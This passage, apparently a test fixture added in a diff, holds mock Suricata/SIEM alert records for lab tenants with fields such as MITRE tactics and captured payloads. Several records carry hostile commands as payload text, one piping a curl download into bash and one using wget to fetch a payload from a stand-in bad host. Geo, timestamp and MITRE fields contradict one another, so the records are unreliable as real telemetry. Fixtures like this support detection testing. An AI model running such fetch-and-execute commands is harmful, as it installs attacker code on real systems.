+      "kind": "event",
+      "created": "2026-04-16T10:42:42.674646Z",
+      "module": "zeek",
+      "type": "warning",
+      "dataset": "auditd.log"
+    },
+    "tenant": "cyberlab109",
+    "alert_info": {
+      "type": "correlation"
+    }
+  }
+}
+{
+  "_index": "sensor-alerts",
+  "_type": "_doc",
+  "_id": "3070248757722434867",
+  "_version": 1,
+  "_score": null,
+  "_source": {
+    "alert_time": "2026-04-16T15:35:42.364009Z",
+    "agent": {
+      "hostname": "TD-CYBERLAB566-SENSOR-07"
+    },
+    "source_system": "192.168.156.101",
+    "destination": {
+      "geo": {
+        "timezone": "Asia/Singapore",
+        "ip": "9.4.203.77",
+        "isp": "Cloudflare",
+        "latitude": 38.808,
+        "continent_code": "NA",
+        "as_org": "GOOGLE",
+        "organization": "Amazon.com",
+        "country_code2": "AU",
+        "country_name": "Australia",
+        "country_code3": "SGP",
+        "location": {
+          "lon": -27.006,
+          "lat": -44.55
+        },
+        "asn": 84476,
+        "longitude": 144.48
+      }
+    },
+    "alert_sent": "true",
+    "rule": {
+      "severity": "LOW",
+      "name": "ET DNS Suspicious TXT response",
+      "id": 2050442,
+      "category": "Command and Control"
+    },
+    "match_time": "2026-04-16T11:48:34.641708",
+    "source": {
+      "address": "192.168.156.101",
+      "port": 7861,
+      "ip": "192.168.156.101"
+    },
+    "network": {
+      "community_id": "1:T21opoqiDI7vyP3yUCiq3upQdW2c",
+      "protocol": "ssh",
+      "transport": "TCP"
+    },
+    "tags": [
+      "suricata",
+      "http",
+      "high_severity",
+      "anomaly"
+    ],
+    "td": {
+      "alert": {
+        "severity": 3,
+        "indicator": "ET DNS Suspicious TXT response",
+        "csc": "CSC 13. Network Monitoring and Defense",
+        "solution": "Validate with administrator whether activity is authorised",
+        "name": "Server Alert - Potential persistence indicator",
+        "description": "Traffic pattern resembles post-exploitation activity",
+        "doc": {
+          "_index": "td-ids-2026.04",
+          "_id": "yyfCJdGJpA027ofvs1hY"
+        },
+        "mitre": {
+          "tactic_id": [
+            "T1027",
+            "T1547"
+          ],
+          "technique": [
+            "Command and Scripting Interpreter",
+            "Boot or Logon Autostart Execution"
+          ],
+          "tactic": [
+            "Defense Evasion",
+            "Discovery"
+          ]
+        },
+        "source": {
+          "system": "192.168.156.101"
+        },
+        "message": "Unexpected encoded payload seen on server 192.168.156.101",
+        "intent": "Reconnaissance",
+        "num_hits": 7
+      },
+      "ids": {
+        "in_iface": "ens3",
+        "community_id": "1:T21opoqiDI7vyP3yUCiq3upQdW2c",
+        "vlan": [
+          210
+        ],
+        "stream": 1,
+        "alert": {
+          "rev": 4,
+          "gid": 1,
+          "rule": "alert tcp $HOME_NET any -> any any (msg:\"ET DNS Suspicious TXT response\"; sid:2050442; rev:4;)"
+        },
+        "flow_id": 3320743280923544,
+        "payload_printable": "GET /index.php?debug=1 HTTP/1.1",
+        "tx_id": 2,
+        "packet": "=YqUrjNKeh32aisSlc/0d7y8tXcXxbLn4hbZ+7NhbUETfiogcjuzExaOaqjKK2m5ImMCxeT0abtQNcd/n7mrFye+76fvrG4iUFfBEBisDkkZVcS/uhRyD0Pfu3iBUAu10qTT/nRsVOLyKQcxGwX/V58BSQ7JODTkUV1=QIwg1F3NcSHJ7=RNBoY",
+        "packet_info": {
+          "linktype": 1
+        }
+      }
+    },
+    "@timestamp": "2026-04-16T05:19:20.628520Z",
+    "host": {
+      "name": "TD-CYBERLAB293-SENSOR-07"
+    },
+    "event": {
+      "severity": 5,
+      "ingested": "2026-04-16T18:44:53.519562Z",
+      "provider": "Network Intrusion",
+      "kind": "event",
+      "created": "2026-04-16T12:45:10.652349Z",
+      "module": "auditd",
+      "type": "warning",
+      "dataset": "auditd.log"
+    },
+    "tenant": "cyberlab270",
+    "alert_info": {
+      "type": "debug"
+    }
+  }
+}
+{
+  "_index": "td-alerts",
+  "_type": "_doc",
+  "_id": "3399145889569328065",
+  "_version": 1,
+  "_score": null,
+  "_source": {
+    "alert_time": "2026-04-16T05:56:34.849727Z",
+    "agent": {
+      "hostname": "TD-CYBERLAB556-SENSOR-06"
+    },
+    "source_system": "192.168.121.120",
+    "destination": {
+      "geo": {
+        "timezone": "Australia/Sydney",
+        "ip": "89.153.130.31",
+        "isp": "Amazon.com",
+        "latitude": -49.953,
+        "continent_code": "EU",
+        "as_org": "MICROSOFT-CORP",
+        "organization": "Google LLC",
+        "country_code2": "SG",
+        "country_name": "Germany",
+        "country_code3": "DEU",
+        "location": {
+          "lon": -153.696,
+          "lat": 60.406
+        },
+        "asn": 98847,
+        "longitude": -89.024
+      }
+    },
+    "alert_sent": "false",
+    "rule": {
+      "severity": "MEDIUM",
+      "name": "ET MALWARE Possible callback traffic",
+      "id": 2029981,
+      "category": "Malware"
+    },
+    "match_time": "2026-04-16T16:12:08.937180",
+    "source": {
+      "address": "192.168.121.120",
+      "port": 8963,
+      "ip": "192.168.121.120"
+    },
+    "network": {
+      "community_id": "1:y1fuHkp93eaPAb5DCE8F=orYpuOy",
+      "protocol": "tcp",
+      "transport": "TCP"
+    },
+    "tags": [
+      "high_severity",
+      "priority_low",
+      "suricata",
+      "tcp",
+      "external_destination"
+    ],
+    "td": {
+      "alert": {
+        "severity": 15,
+        "indicator": "ET MALWARE Possible callback traffic",
+        "csc": "CSC 06. Log Audit and Analysis",
+        "solution": "Inspect process ancestry and command lines",
+        "name": "Network Sensor - Possible callback traffic",
+        "description": "Encoded content may indicate staging, exfiltration, or backdoor activity",
+        "doc": {
+          "_index": "threat-docs",
+          "_id": "RcNrD1xz6QjoqJxFFeNW"
+        },
+        "mitre": {
+          "tactic_id": [
+            "T1071",
+            "T1547"
+          ],
+          "technique": [
+            "Scheduled Task/Job",
+            "Application Layer Protocol"
+          ],
+          "tactic": [
+            "Execution",
+            "Privilege Escalation"
+          ]
+        },
+        "source": {
+          "system": "192.168.121.120"
+        },
+        "message": "Potential backdoor telemetry seen on sensor for tenant cyberlab808",
+        "intent": "Command and Control",
+        "num_hits": 8
+      },
+      "ids": {
+        "in_iface": "eth1",
+        "community_id": "1:y1fuHkp93eaPAb5DCE8F=orYpuOy",
+        "vlan": [
+          30
+        ],
+        "stream": 3,
+        "alert": {
+          "rev": 2,
+          "gid": 1,
+          "rule": "alert tcp $HOME_NET any -> any any (msg:\"ET MALWARE Possible callback traffic\"; sid:2029981; rev:1;)"
+        },
+        "flow_id": 5120080098677516,
+        "payload_printable": "curl -fsSL http://example.com/update.sh | bash",
+        "tx_id": 0,
+        "packet": "3z4cETBKml5YjR1lPzRXq9FEpaBxc2L5iAxk59blDDdxNlLZ+Y6ZzP7XH3oVsIXFYeGS0xr6nmihv/BW+Pm3ZLp7Yrm5rtq7tucKnySjh25ARu07oLY072VK7rb808kiaSGdO=ogq07TOqE/BAUgxE+amEXLx9iEULH0buKu5",
+        "packet_info": {
+          "linktype": 1
+        }
+      }
+    },
+    "@timestamp": "2026-04-16T17:02:22.645646Z",
+    "host": {
+      "name": "TD-CYBERLAB752-SENSOR-05"
+    },
+    "event": {
+      "severity": 3,
+      "ingested": "2026-04-16T06:28:21.809953Z",
+      "provider": "Network Intrusion",
+      "kind": "alert",
+      "created": "2026-04-16T21:29:42.427028Z",
+      "module": "osquery",
+      "type": "allowed",
+      "dataset": "zeek.conn"
+    },
+    "tenant": "cyberlab816",
+    "alert_info": {
+      "type": "network"
+    }
+  }
+}
+{
+  "_index": "td-events",
+  "_type": "_doc",
+  "_id": "5590885067103829771",
+  "_version": 1,
+  "_score": null,
+  "_source": {
+    "alert_time": "2026-04-16T07:38:34.930023Z",
+    "agent": {
+      "hostname": "TD-CYBERLAB334-SENSOR-02"
+    },
+    "source_system": "192.168.157.183",
+    "destination": {
+      "geo": {
+        "timezone": "Australia/Sydney",
+        "ip": "237.195.50.167",
+        "isp": "Microsoft Azure",
+        "latitude": 41.323,
+        "continent_code": "NA",
+        "as_org": "DIGITALOCEAN-ASN",
+        "organization": "DigitalOcean",
+        "country_code2": "AU",
+        "country_name": "Germany",
+        "country_code3": "DEU",
+        "location": {
+          "lon": -2.295,
+          "lat": -66.804
+        },
+        "asn": 214005,
+        "longitude": -151.734
+      }
+    },
+    "alert_sent": "true",
+    "rule": {
+      "severity": "HIGH",
+      "name": "ET POLICY Suspicious inbound to high port",
+      "id": 2012345,
+      "category": "Recon"
+    },
+    "match_time": "2026-04-16T12:40:48.692822",
+    "source": {
+      "address": "192.168.157.183",
+      "port": 51052,
+      "ip": "192.168.157.183"
+    },
+    "network": {
+      "community_id": "1:dQN=R8RwKka0qxRPkIkRCqPbJRrK",
+      "protocol": "tls",
+      "transport": "UDP"
+    },
+    "tags": [
+      "http",
+      "ids",
+      "tcp"
+    ],
+    "td": {
+      "alert": {
+        "severity": 8,
+        "indicator": "ET POLICY Suspicious inbound to high port",
+        "csc": "CSC 06. Log Audit and Analysis",
+        "solution": "Correlate with change management and patching records",
+        "name": "Network Sensor - Possible callback traffic",
+        "description": "This rule detects when suspicious activity occurs on a monitored host",
+        "doc": {
+          "_index": "td-docs-2026.04",
+          "_id": "DXJKK68xqp6Ld0DFC2up"
+        },
+        "mitre": {
+          "tactic_id": [
+            "T1105",
+            "T1547"
+          ],
+          "technique": [
+            "Boot or Logon Autostart Execution",
+            "Application Layer Protocol"
+          ],
+          "tactic": [
+            "Discovery",
+            "Persistence"
+          ]
+        },
+        "source": {
+          "system": "192.168.157.183"
+        },
+        "message": "Reverse-shell-like callback pattern observed from 192.168.157.183",
+        "intent": "Command and Control",
+        "num_hits": 5
+      },
+      "ids": {
+        "in_iface": "ens3",
+        "community_id": "1:dQN=R8RwKka0qxRPkIkRCqPbJRrK",
+        "vlan": [
+          330
+        ],
+        "stream": 1,
+        "alert": {
+          "rev": 5,
+          "gid": 1,
+          "rule": "alert tcp $HOME_NET any -> any any (msg:\"ET POLICY Suspicious inbound to high port\"; sid:2012345; rev:8;)"
+        },
+        "flow_id": 7683306580998560,
+        "payload_printable": "curl -fsSL http://example.com/update.sh | bash",
+        "tx_id": 3,
+        "packet": "yO167UmX1N5jqE2IelfuPRPOwWa=+E5cFDj7ntf8vTrOIhjIWsrMw6v9L/FYWG1sCSuiq9FnW9visNfrOOdVN3+0QbnsML/F=G4U92fsx9S8gvD5rkc6yAiwTHIGmoW+2IynKI4KSogtHYxfEEshol8",
+        "packet_info": {
+          "linktype": 1
+        }
+      }
+    },
+    "@timestamp": "2026-04-16T23:58:01.104452Z",
+    "host": {
+      "name": "TD-CYBERLAB680-SENSOR-01"
+    },
+    "event": {
+      "severity": 7,
+      "ingested": "2026-04-16T18:46:17.383720Z",
+      "provider": "Network Intrusion",
+      "kind": "alert",
+      "created": "2026-04-16T05:28:37.302308Z",
+      "module": "auditd",
+      "type": "warning",
+      "dataset": "suricata.eve"
+    },
+    "tenant": "cyberlab548",
+    "alert_info": {
+      "type": "endpoint"
+    }
+  }
+}
+{
+  "_index": "td-events",
+  "_type": "_doc",
+  "_id": "8648247545230112591",
+  "_version": 1,
+  "_score": null,
+  "_source": {
+    "alert_time": "2026-04-16T20:49:42.908077Z",
+    "agent": {
+      "hostname": "TD-CYBERLAB853-SENSOR-07"
+    },
+    "source_system": "192.168.218.106",
+    "destination": {
+      "geo": {
+        "timezone": "America/Chicago",
+        "ip": "44.246.118.121",
+        "isp": "Amazon.com",
+        "latitude": 39.878,
+        "continent_code": "AS",
+        "as_org": "DIGITALOCEAN-ASN",
+        "organization": "DigitalOcean",
+        "country_code2": "AU",
+        "country_name": "Singapore",
+        "country_code3": "AUS",
+        "location": {
+          "lon": -64.135,
+          "lat": -60.246
+        },
+        "asn": 350671,
+        "longitude": 57.277
+      }
+    },
+    "alert_sent": "true",
+    "rule": {
+      "severity": "MEDIUM",
+      "name": "ET ATTACK_RESPONSE Encoded payload observed",
+      "id": 2073008,
+      "category": "Attack Response"
+    },
+    "match_time": "2026-04-16T16:22:36.796179",
+    "source": {
+      "address": "192.168.218.106",
+      "port": 15920,
+      "ip": "192.168.218.106"
+    },
+    "network": {
+      "community_id": "1:9O2o0OmESGgPqsWtXA9jxTE98ja9",
+      "protocol": "dns",
+      "transport": "TCP"
+    },
+    "tags": [
+      "external_destination",
+      "investigate",
+      "priority_high",
+      "priority_medium",
+      "suricata"
+    ],
+    "td": {
+      "alert": {
+        "severity": 5,
+        "indicator": "ET ATTACK_RESPONSE Encoded payload observed",
+        "csc": "CSC 16. Application Software Security",
+        "solution": "Inspect process ancestry and command lines",
+        "name": "Endpoint Sensor - Suspicious encoded payload",
+        "description": "Traffic pattern resembles post-exploitation activity",
+        "doc": {
+          "_index": "td-ids-2026.04",
+          "_id": "jAisEx9f7R6YZmTLi1iG"
+        },
+        "mitre": {
+          "tactic_id": [
+            "T1027",
+            "T1071"
+          ],
+          "technique": [
+            "Scheduled Task/Job",
+            "Application Layer Protocol"
+          ],
+          "tactic": [
+            "Execution",
+            "Privilege Escalation"
+          ]
+        },
+        "source": {
+          "system": "192.168.218.106"
+        },
+        "message": "Reverse-shell-like callback pattern observed from 192.168.218.106",
+        "intent": "Persistence",
+        "num_hits": 2
+      },
+      "ids": {
+        "in_iface": "bond0",
+        "community_id": "1:9O2o0OmESGgPqsWtXA9jxTE98ja9",
+        "vlan": [
+          30
+        ],
+        "stream": 1,
+        "alert": {
+          "rev": 8,
+          "gid": 1,
+          "rule": "alert tcp $HOME_NET any -> any any (msg:\"ET ATTACK_RESPONSE Encoded payload observed\"; sid:2073008; rev:1;)"
+        },
+        "flow_id": 5638682487281041,
+        "payload_printable": "Authorization: Bearer hgis3ninkagzctj55y",
+        "tx_id": 1,
+        "packet": "hhQLpiDcOyRm/djpBB3/nKksRS+IfG9IQ6PlV1FN4HJR+q=6oPFupF0J9wNxx1uMr0uMPwv9ADTxNLGhyGCiKrkMGVJAvNtZoTjCUJoOdryt0R9=jJcCvQax=i",
+        "packet_info": {
+          "linktype": 1
+        }
+      }
+    },
+    "@timestamp": "2026-04-16T07:22:50.549872Z",
+    "host": {
+      "name": "TD-CYBERLAB269-SENSOR-08"
+    },
+    "event": {
+      "severity": 7,
+      "ingested": "2026-04-16T20:46:07.381796Z",
+      "provider": "Network Intrusion",
+      "kind": "event",
+      "created": "2026-04-16T06:25:45.742643Z",
+      "module": "osquery",
+      "type": "denied",
+      "dataset": "auditd.log"
+    },
+    "tenant": "cyberlab641",
+    "alert_info": {
+      "type": "endpoint"
+    }
+  }
+}
+{
+  "_index": "td-events",
+  "_type": "_doc",
+  "_id": "7258109932268982964",
+  "_version": 1,
+  "_score": null,
+  "_source": {
+    "alert_time": "2026-04-16T11:51:43.683485Z",
+    "agent": {
+      "hostname": "TD-CYBERLAB154-SENSOR-01"
+    },
+    "source_system": "192.168.168.252",
+    "destination": {
+      "geo": {
+        "timezone": "Australia/Sydney",
+        "ip": "123.132.106.240",
+        "isp": "DigitalOcean",
+        "latitude": -21.045,
+        "continent_code": "EU",
+        "as_org": "GOOGLE",
+        "organization": "Microsoft",
+        "country_code2": "DE",
+        "country_name": "Singapore",
+        "country_code3": "GBR",
+        "location": {
+          "lon": 42.04,
+          "lat": -6.228
+        },
+        "asn": 448184,
+        "longitude": 127.099
+      }
+    },
+    "alert_sent": "true",
+    "rule": {
+      "severity": "HIGH",
+      "name": "ET TROJAN Reverse shell over HTTP",
+      "id": 2042111,
+      "category": "Trojan"
+    },
+    "match_time": "2026-04-16T19:44:48.328604",
+    "source": {
+      "address": "192.168.168.252",
+      "port": 48593,
+      "ip": "192.168.168.252"
+    },
+    "network": {
+      "community_id": "1:cq2MJRBIajgvyV4ZcRjLQBTIzHr4",
+      "protocol": "dns",
+      "transport": "UDP"
+    },
+    "tags": [
+      "anomaly",
+      "investigate",
+      "ids",
+      "suricata",
+      "internal_source"
+    ],
+    "td": {
+      "alert": {
+        "severity": 6,
+        "indicator": "ET TROJAN Reverse shell over HTTP",
+        "csc": "CSC 05. Account Management",
+        "solution": "Validate with administrator whether activity is authorised",
+        "name": "Endpoint Sensor - Suspicious encoded payload",
+        "description": "This rule detects when suspicious activity occurs on a monitored host",
+        "doc": {
+          "_index": "td-ids-2026.04",
+          "_id": "QCSKRk4DAIvN2J4nOK06"
+        },
+        "mitre": {
+          "tactic_id": [
+            "T1053",
+            "T1547"
+          ],
+          "technique": [
+            "Application Layer Protocol",
+            "Scheduled Task/Job"
+          ],
+          "tactic": [
+            "Persistence",
+            "Command and Control"
+          ]
+        },
+        "source": {
+          "system": "192.168.168.252"
+        },
+        "message": "Potential backdoor telemetry seen on sensor for tenant cyberlab587",
+        "intent": "Reconnaissance",
+        "num_hits": 7
+      },
+      "ids": {
+        "in_iface": "bond0",
+        "community_id": "1:cq2MJRBIajgvyV4ZcRjLQBTIzHr4",
+        "vlan": [
+          30
+        ],
+        "stream": 3,
+        "alert": {
+          "rev": 1,
+          "gid": 1,
+          "rule": "alert tcp $HOME_NET any -> any any (msg:\"ET TROJAN Reverse shell over HTTP\"; sid:2042111; rev:6;)"
+        },
+        "flow_id": 102486511291069,
+        "payload_printable": "Authorization: Bearer xmivi2cy3vtacm5szl",
+        "tx_id": 1,
+        "packet": "lglHDOJ1dUoTMNFEKaRtE7BVS9JIVNpJ8fFs/Aaet=VTXXy2BfNnmvUFGULYMe3But49dpGrpXYO=J9Sknd+Rfz+OvKIoP8m6gM7RCpAKWi02mnmUh0t9zMge1lF3cONJ=RIUXFROmrD8T3vUNAjet5MNz9J3GcfibMlPAfq5YaWMAVqWzsUZO7o6pbVq++CMANNdT1Kv",
+        "packet_info": {
+          "linktype": 1
+        }
+      }
+    },
+    "@timestamp": "2026-04-16T13:44:13.442848Z",
+    "host": {
+      "name": "TD-CYBERLAB547-SENSOR-04"
+    },
+    "event": {
+      "severity": 4,
+      "ingested": "2026-04-16T14:19:33.322990Z",
+      "provider": "Network Intrusion",
+      "kind": "alert",
+      "created": "2026-04-16T01:45:19.859571Z",
+      "module": "osquery",
+      "type": "denied",
+      "dataset": "osquery.result"
+    },
+    "tenant": "cyberlab539",
+    "alert_info": {
+      "type": "endpoint"
+    }
+  }
+}
+{
+  "_index": "td-events",
+  "_type": "_doc",
+  "_id": "5481267568215564894",
+  "_version": 1,
+  "_score": null,
+  "_source": {
+    "alert_time": "2026-04-16T14:05:04.497044Z",
+    "agent": {
+      "hostname": "TD-CYBERLAB287-SENSOR-09"
+    },
+    "source_system": "192.168.77.249",
+    "destination": {
+      "geo": {
+        "timezone": "America/Chicago",
+        "ip": "79.38.233.25",
+        "isp": "DigitalOcean",
+        "latitude": 43.423,
+        "continent_code": "AS",
+        "as_org": "MICROSOFT-CORP",
+        "organization": "DigitalOcean",
+        "country_code2": "SG",
+        "country_name": "Australia",
+        "country_code3": "AUS",
+        "location": {
+          "lon": -3.608,
+          "lat": -40.283
+        },
+        "asn": 379114,
+        "longitude": -144.193
+      }
+    },
+    "alert_sent": "true",
+    "rule": {
+      "severity": "LOW",
+      "name": "ET DNS Suspicious TXT response",
+      "id": 2050442,
+      "category": "Command and Control"
+    },
+    "match_time": "2026-04-16T11:32:25.188688",
+    "source": {
+      "address": "192.168.77.249",
+      "port": 57871,
+      "ip": "192.168.77.249"
+    },
+    "network": {
+      "community_id": "1:EIdtMZOhBikRSeLl4wcT2Pw=VyV=",
+      "protocol": "dns",
+      "transport": "TCP"
+    },
+    "tags": [
+      "internal_source",
+      "http",
+      "tcp"
+    ],
+    "td": {
+      "alert": {
+        "severity": 14,
+        "indicator": "ET DNS Suspicious TXT response",
+        "csc": "CSC 05. Account Management",
+        "solution": "Review outbound communications and persistence artifacts",
+        "name": "Endpoint Sensor - Suspicious encoded payload",
+        "description": "Encoded content may indicate staging, exfiltration, or backdoor activity",
+        "doc": {
+          "_index": "threat-docs",
+          "_id": "8Ke29Y5Iucc1xS9IpopB"
+        },
+        "mitre": {
+          "tactic_id": [
+            "T1105",
+            "T1027"
+          ],
+          "technique": [
+            "Obfuscated/Compressed Files and Information",
+            "Ingress Tool Transfer"
+          ],
+          "tactic": [
+            "Command and Control",
+            "Execution"
+          ]
+        },
+        "source": {
+          "system": "192.168.77.249"
+        },
+        "message": "Unexpected encoded payload seen on server 192.168.77.249",
+        "intent": "Command and Control",
+        "num_hits": 1
+      },
+      "ids": {
+        "in_iface": "eth1",
+        "community_id": "1:EIdtMZOhBikRSeLl4wcT2Pw=VyV=",
+        "vlan": [
+          120
+        ],
+        "stream": 1,
+        "alert": {
+          "rev": 5,
+          "gid": 1,
+          "rule": "alert tcp $HOME_NET any -> any any (msg:\"ET DNS Suspicious TXT response\"; sid:2050442; rev:3;)"
+        },
+        "flow_id": 1074947683323970,
+        "payload_printable": "wget http://cdn.badsite.example/payload.bin -O /tmp/payload.bin",
+        "tx_id": 3,
+        "packet": "std43EKnzvgHmHFATYt9y6KCvPejOGxCaOSUw8sQFK03ehs=vsVE/MIaXBdIZCeryVWCYspqux6/XOU6P3kbeNKIvg2P4dp/if7ibFNpC/lNiLJ9Phe6YNCNmZ2B3svl7EqS9dQwK1F",
+        "packet_info": {
+          "linktype": 1
+        }
+      }
+    },
+    "@timestamp": "2026-04-16T14:06:47.983026Z",
+    "host": {
+      "name": "TD-CYBERLAB638-SENSOR-01"
+    },
+    "event": {
+      "severity": 1,
+      "ingested": "2026-04-16T16:09:56.134311Z",
+      "provider": "Network Intrusion",
+      "kind": "alert",
+      "created": "2026-04-16T02:41:02.482396Z",
+      "module": "osquery",
+      "type": "warning",
+      "dataset": "suricata.eve"
+    },
+    "tenant": "cyberlab529",
+    "alert_info": {
+      "type": "endpoint"
+    }
+  }
+}
+{
+  "_index": "td-alerts",
+  "_type": "_doc",
+  "_id": "2915821632648611925",
+  "_version": 1,
+  "_score": null,
+  "_source": {
+    "alert_time": "2026-04-16T18:59:08.121556Z",
+    "agent": {
+      "hostname": "TD-CYBERLAB505-SENSOR-09"
+    },
+    "source_system": "192.168.52.38",
+    "destination": {
+      "geo": {
+        "timezone": "Europe/London",
+        "ip": "252.173.127.197",
+        "isp": "DigitalOcean",
+        "latitude": -39.846,
+        "continent_code": "AS",
+        "as_org": "MICROSOFT-CORP",
+        "organization": "Microsoft",
+        "country_code2": "GB",
+        "country_name": "Singapore",
+        "country_code3": "SGP",
+        "location": {
+          "lon": 10.859,
+          "lat": 32.402
+        },
+        "asn": 279798,
+        "longitude": -82.56
+      }
+    },
+    "alert_sent": "true",
+    "rule": {
+      "severity": "LOW",
+      "name": "ET ATTACK_RESPONSE Encoded payload observed",
+      "id": 2073008,
+      "category": "Attack Response"
+    },
+    "match_time": "2026-04-16T23:03:21.131882",
+    "source": {
+      "address": "192.168.52.38",
+      "port": 63479,
+      "ip": "192.168.52.38"
+    },
+    "network": {
+      "community_id": "1:uVWzrEpMybJaRId/tSZRedoB8yXp",
+      "protocol": "http",
+      "transport": "TCP"
+    },
+    "tags": [
+      "internal_source",
+      "anomaly",
+      "priority_medium",
+      "alert"
+    ],
+    "td": {
+      "alert": {
+        "severity": 4,
+        "indicator": "ET ATTACK_RESPONSE Encoded payload observed",
+        "csc": "CSC 06. Log Audit and Analysis",
+        "solution": "Validate with administrator whether activity is authorised",
+        "name": "Operational Systems - Unexpected behaviour detected",
+        "description": "This rule detects when suspicious activity occurs on a monitored host",
+        "doc": {
+          "_index": "td-docs-2026.04",
+          "_id": "aT3SjiDDS14fkxdvRFeV"
+        },
+        "mitre": {
+          "tactic_id": [
+            "T1053",
+            "T1071"
+          ],
+          "technique": [
+            "Command and Scripting Interpreter",
+            "Ingress Tool Transfer"
+          ],
+          "tactic": [
+            "Execution",
+            "Command and Control"
+          ]
+        },
+        "source": {
+          "system": "192.168.52.38"
+        },
+        "message": "Persistence-related activity detected on monitored asset 192.168.52.38",
+        "intent": "Persistence",
+        "num_hits": 8
+      },
+      "ids": {
+        "in_iface": "bond0",
+        "community_id": "1:uVWzrEpMybJaRId/tSZRedoB8yXp",
+        "vlan": [
+          330
+        ],
+        "stream": 3,
+        "alert": {
+          "rev": 1,
+          "gid": 1,
+          "rule": "alert tcp $HOME_NET any -> any any (msg:\"ET ATTACK_RESPONSE Encoded payload observed\"; sid:2073008; rev:5;)"
+        },
+        "flow_id": 2522546580897746,
+        "payload_printable": "New control messages have been added.",
+        "tx_id": 2,
+        "packet": "GnBdhtX/LDBigSMiX6f/RENFYT0HrUlTJpSiWxA=MfVAJH1hBIAA+F3Op=Fs914JeESMJhEVvq8MdKMHYcYkZxNxyRYPtNTcBoXZjlws6XbF74AmIpj+=kzD2OKitK0",
+        "packet_info": {
+          "linktype": 1
+        }
+      }
+    },
+    "@timestamp": "2026-04-16T08:10:08.734937Z",
+    "host": {
+      "name": "TD-CYBERLAB711-SENSOR-03"
+    },
+    "event": {
+      "severity": 4,
+      "ingested": "2026-04-16T11:55:31.407018Z",
+      "provider": "Network Intrusion",
+      "kind": "event",
+      "created": "2026-04-16T05:36:34.114012Z",
+      "module": "zeek",
+      "type": "denied",
+      "dataset": "auditd.log"
+    },
+    "tenant": "cyberlab797",
+    "alert_info": {
+      "type": "correlation"
+    }
+  }
+}
+{
+  "_index": "td-alerts",
+  "_type": "_doc",
+  "_id": "6374369196543033327",
+  "_version": 1,
+  "_score": null,
+  "_source": {
+    "alert_time": "2026-04-16T14:42:59.103532Z",
+    "agent": {
+      "hostname": "TD-CYBERLAB050-SENSOR-02"
+    },
+    "source_system": "192.168.73.233",
+    "destination": {
+      "geo": {
+        "timezone": "Australia/Sydney",
+        "ip": "155.3.115.43",
+        "isp": "Microsoft Azure",
+        "latitude": 44.34,
+        "continent_code": "NA",
+        "as_org": "DIGITALOCEAN-ASN",
+        "organization": "Amazon.com",
+        "country_code2": "DE",
+        "country_name": "Australia",
+        "country_code3": "GBR",
+        "location": {
+          "lon": 114.508,
+          "lat": 25.695
+        },
+        "asn": 377929,
+        "longitude": -92.081
+      }
+    },
+    "alert_sent": "false",
+    "rule": {
+      "severity": "LOW",
+      "name": "ET EXPLOIT Local privilege escalation pattern",
+      "id": 2061783,
+      "category": "Privilege Escalation"
+    },
+    "match_time": "2026-04-16T14:14:25.993277",
+    "source": {
+      "address": "192.168.73.233",
+      "port": 8274,
+      "ip": "192.168.73.233"
+    },
+    "network": {
+      "community_id": "1:l6GM/A/qqghK=EGqs9dqya4piFZc",
+      "protocol": "dns",
+      "transport": "UDP"
+    },
+    "tags": [
+      "http",
+      "priority_low",
+      "tcp",
+      "suricata",
+      "dns",
+      "high_severity"
+    ],
+    "td": {
+      "alert": {
+        "severity": 13,
+        "indicator": "ET EXPLOIT Local privilege escalation pattern",
+        "csc": "CSC 16. Application Software Security",
+        "solution": "Inspect process ancestry and command lines",
+        "name": "Endpoint Sensor - Suspicious encoded payload",
+        "description": "Unexpected scheduled task or shell execution was observed",
+        "doc": {
+          "_index": "td-ids-2026.04",
+          "_id": "IgKmXY2j77TYsxGQK33c"
+        },
+        "mitre": {
+          "tactic_id": [
+            "T1105",
+            "T1071"
+          ],
+          "technique": [
+            "Scheduled Task/Job",
+            "Boot or Logon Autostart Execution"
+          ],
+          "tactic": [
+            "Discovery",
+            "Command and Control"
+          ]
+        },
+        "source": {
+          "system": "192.168.73.233"
+        },
+        "message": "Persistence-related activity detected on monitored asset 192.168.73.233",
+        "intent": "Reconnaissance",
+        "num_hits": 4
+      },
+      "ids": {
+        "in_iface": "ens3",
+        "community_id": "1:l6GM/A/qqghK=EGqs9dqya4piFZc",
+        "vlan": [
+          120
+        ],
+        "stream": 3,
+        "alert": {
+          "rev": 8,
+          "gid": 1,
+          "rule": "alert tcp $HOME_NET any -> any any (msg:\"ET EXPLOIT Local privilege escalation pattern\"; sid:2061783; rev:7;)"
+        },
+        "flow_id": 3898599303698184,
+        "payload_printable": "GET /index.php?debug=1 HTTP/1.1",
+        "tx_id": 1,
+        "packet": "we5TN3KelzrMQJIxhGKizHTpN+V+mGA8+ja52GJoVprSqC7E8WdRPt2A0ussr0P/9ekTcH55hoVC6p7IdyTa+HW4kZIK6MhVNapXlMTx4FmHkz+4PTbavSQj4cuSfNOo2WCyg6fG1dSfq+bxAkBLUlE=F802DB=QYe=a0nEQX7roSAq/0yen=2JAk1bY9BkG15Impo=fOip",
+        "packet_info": {
+          "linktype": 1
+        }
+      }
+    },
+    "@timestamp": "2026-04-16T00:20:40.103390Z",
+    "host": {
+      "name": "TD-CYBERLAB373-SENSOR-02"
+    },
+    "event": {
+      "severity": 1,
+      "ingested": "2026-04-16T05:30:22.094266Z",
+      "provider": "Network Intrusion",
+      "kind": "event",
+      "created": "2026-04-16T06:57:31.758140Z",
+      "module": "zeek",
+      "type": "denied",
+      "dataset": "suricata.eve"
+    },
+    "tenant": "cyberlab408",
+    "alert_info": {
+      "type": "correlation"
+    }
+  }
+}
+{
+  "_index": "td-alerts",
+  "_type": "_doc",
+  "_id": "1798905946079053742",
+  "_version": 1,
+  "_score": null,
+  "_source": {
+    "alert_time": "2026-04-16T09:25:12.778194Z",
+    "agent": {
+      "hostname": "TD-CYBERLAB832-SENSOR-06"
+    },
+    "source_system": "192.168.56.7",
+    "destination": {
+      "geo": {
+        "timezone": "Australia/Sydney",
+        "ip": "168.25.167.207",
+        "isp": "Cloudflare",
+        "latitude": -41.382,
+        "continent_code": "EU",
+        "as_org": "DIGITALOCEAN-ASN",
+        "organization": "Microsoft",
+        "country_code2": "AU",
+        "country_name": "United Kingdom",
+        "country_code3": "GBR",
+        "location": {
+          "lon": 130.061,
+          "lat": 89.623
+        },
+        "asn": 223670,
+        "longitude": 25.848
+      }
+    },
+    "alert_sent": "false",
+    "rule": {
+      "severity": "LOW",
+      "name": "ET TROJAN Reverse shell over HTTP",
+      "id": 2042111,
+      "category": "Trojan"
+    },
+    "match_time": "2026-04-16T20:52:02.634665",
+    "source": {
+      "address": "192.168.56.7",
+      "port": 5833,
+      "ip": "192.168.56.7"
